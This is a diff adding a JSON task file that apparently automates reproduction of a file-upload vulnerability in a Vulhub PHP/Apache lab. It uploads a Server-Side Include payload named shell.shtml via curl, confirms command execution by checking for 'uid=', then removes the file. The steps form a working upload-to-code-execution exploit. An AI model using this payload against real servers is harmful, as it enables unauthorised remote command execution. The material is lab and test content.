@@ -1,0 +1,26 @@
+{
+  "tasks": [
+    {
+        "id": "wait environment",
+        "command": "sleep 40"
+    },
+    {
+      "id": "send exploit to server",
+      "command": "echo '<!--#exec cmd=\"id\" -->' | curl -X POST \"http://{ip}:80/upload.php\" -H \"Accept-Encoding: gzip, deflate\" -H \"Accept: */*\" -H \"Accept-Language: en\" -H \"User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)\" -H \"Connection: close\" -F \"file_upload=@-;filename=shell.shtml;type=text/html\" -o /dev/null "
+    },
+    {
+      "id": "verify",
+      "command": "curl http://{ip}:80/shell.shtml",
+      "expect": "uid="
+    },
+    {
+      "id": "clean up",
+      "command": "docker exec -it $(docker ps -q --filter ancestor=vulhub/php:7.4.33-apache) rm /var/www/html/shell.shtml"
+    },
+    {
+      "id": "verify",
+      "command": "curl http://{ip}:80/shell.shtml",
+      "expect": "404"
+    }
+  ]
+}
